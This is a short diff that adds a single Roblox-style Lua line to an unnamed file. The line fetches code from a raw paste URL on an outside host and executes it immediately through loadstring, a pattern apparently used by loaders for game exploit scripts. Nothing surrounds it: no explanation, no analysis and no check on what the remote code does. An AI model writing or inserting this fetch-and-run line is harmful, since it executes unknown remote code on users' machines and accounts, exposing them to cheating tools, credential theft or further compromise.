@@ -1,0 +1,2 @@
+
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/bL4c1ziQ9GsnFj28/raw"))()
